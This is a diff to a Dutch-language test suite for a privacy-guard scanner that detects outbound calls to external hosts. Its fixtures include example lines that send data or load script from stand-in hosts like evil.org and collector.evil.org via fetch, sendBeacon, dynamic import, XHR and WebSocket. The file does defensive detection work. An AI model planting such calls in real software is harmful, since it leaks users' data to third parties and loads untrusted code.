@@ -69,6 +69,20 @@ describe('privacy-guard: moet falen', () => {
     ['data-src (lazy loading)', 'index.html', '<img data-src="//cdn.evil.org/x.png">', 'cdn.evil.org'],
     ['DSL-syntax met vierkante haak', 'src/a.ts', '[qr: https://evil.org]', 'evil.org'],
     ['JSX-attribuut', 'src/a.tsx', "<img src={'//cdn.evil.org/x.png'} />", 'cdn.evil.org'],
+    // Protocol-relatief in JS-aanroepen: op een https-pagina wordt dat https://host.
+    ['fetch protocol-relatief', 'src/a.ts', 'fetch("//evil.org/x")', 'evil.org'],
+    ['dynamische import protocol-relatief', 'src/a.ts', 'import("//evil.org/a.js")', 'evil.org'],
+    ['sendBeacon protocol-relatief', 'src/a.ts', "navigator.sendBeacon('//collector.evil.org/c', d)", 'collector.evil.org'],
+    ['sendBeacon zonder pad', 'src/a.ts', 'navigator.sendBeacon("//evil.org")', 'evil.org'],
+    ['new URL protocol-relatief', 'src/a.ts', "new URL('//evil.org', location)", 'evil.org'],
+    ['XHR protocol-relatief', 'src/a.ts', "xhr.open('POST','//evil.org')", 'evil.org'],
+    ['WebSocket protocol-relatief', 'src/a.ts', 'new WebSocket(`//ws.evil.org/s`)', 'ws.evil.org'],
+    ['spatie na het aanhalingsteken', 'src/a.ts', "fetch(' //evil.org/x')", 'evil.org'],
+    ['geminificeerd in dist', 'dist/assets/i.js', 'n.sendBeacon("//collector.evil.org/c",JSON.stringify(e))', 'collector.evil.org'],
+    ['JSON-geëscapet protocol-relatief', 'dist/a.json', '{"u":"\\/\\/evil.org\\/x"}', 'evil.org'],
+    ['protocol-relatief IPv4', 'src/a.ts', "fetch('//192.0.2.1/x')", '192.0.2.1'],
+    ['protocol-relatief IPv6', 'src/a.ts', "fetch('//[2001:db8::1]/x')", '[2001:db8::1]'],
+    ['protocol-relatief in HTML-inline script', 'index.html', "<script>fetch('//evil.org')</script>", 'evil.org'],
   ])('%s', (_naam, pad, inhoud, host) => {
     const gevonden = overtredingen(pad, inhoud)
     expect(gevonden.map((o) => o.host)).toEqual([host])
@@ -88,6 +102,11 @@ describe('privacy-guard: moet falen', () => {
     const gevonden = overtredingen('src/a.ts', 'fetch(`https://${host}/x`)')
     expect(gevonden).toHaveLength(1)
     expect(gevonden[0].host).toBe('(ongeldige host)')
+  })
+
+  it('markeert een protocol-relatieve template-URL met runtime-host', () => {
+    const gevonden = overtredingen('src/a.ts', 'fetch(`//${host}/x`)')
+    expect(gevonden.map((o) => o.host)).toEqual(['(ongeldige host)'])
   })
 
   it('markeert een niet-ASCII-hostnaam (IDN-homoniemen)', () => {
@@ -113,6 +132,12 @@ describe('privacy-guard: moet slagen', () => {
     ['JS-commentaar is geen protocol-relatieve URL', 'src/a.ts', '// fonts.example.org is niet meer nodig'],
     ['URL-schema zonder host (opbouw van een prefix)', 'src/a.ts', "s.startsWith('https://')"],
     ['beletselteken in commentaar', 'src/a.ts', '// een <img src="https://..."> mag niet'],
+    ['string met alleen //', 'src/a.ts', "const p = '//' + pad"],
+    ['commentaar in een string', 'src/a.ts', "const s = '// niet meer nodig'"],
+    ['sourceMappingURL in een string', 'dist/a.js', 'e+"//# sourceMappingURL="+u'],
+    ['protocol-relatief naar gereserveerd domein', 'src/a.ts', "fetch('//api.voorbeeld.example/x')"],
+    ['protocol-relatief naar de allowlist', 'src/a.ts', "fetch('//graph.microsoft.com/v1.0/me')"],
+    ['enkel label na // (geen extern domein)', 'src/a.ts', "const s = '//foo'"],
   ])('%s', (_naam, pad, inhoud) => {
     expect(overtredingen(pad, inhoud)).toEqual([])
   })
